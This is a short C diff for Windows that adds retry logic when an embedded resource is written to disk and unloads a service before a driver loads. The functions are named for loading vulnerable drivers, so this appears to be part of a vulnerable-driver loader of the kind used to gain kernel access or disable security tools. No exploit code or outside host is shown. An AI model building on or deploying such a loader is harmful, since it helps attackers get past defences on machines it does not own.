@@ -2448,8 +2448,16 @@ static BOOL ExtractResource(int resId, LPCWSTR outPath)
     PVOID data = LockResource(hData);
     if (!data || !sz) return FALSE;
 
-    HANDLE hFile = CreateFileW(outPath, GENERIC_WRITE, 0, NULL,
-        CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    DeleteFileW(outPath);
+
+    HANDLE hFile = INVALID_HANDLE_VALUE;
+    for (int retry = 0; retry < 5; retry++) {
+        hFile = CreateFileW(outPath, GENERIC_WRITE, 0, NULL,
+            CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (hFile != INVALID_HANDLE_VALUE) break;
+        Sleep(200);
+        DeleteFileW(outPath);
+    }
     if (hFile == INVALID_HANDLE_VALUE) return FALSE;
     DWORD written = 0;
     BOOL ok = WriteFile(hFile, data, sz, &written, NULL) && written == sz;
@@ -2813,6 +2821,9 @@ static BOOL TryOneVulnDriver(LPCWSTR tmpDir, LPCWSTR fileName, LPCWSTR svcName,
         if (GetFileAttributesW(drvPath) == INVALID_FILE_ATTRIBUTES) {
             LogInfo(L"%s: file not found (%s), skip", label, fileName); return FALSE; }
     }
+
+    SvcUnload(svcName);
+    Sleep(100);
 
     LogInfo(L"%s: loading %s...", label, fileName);
     if (!TryLoadVulnDriver(tmpDir, fileName, svcName, devName, type)) {
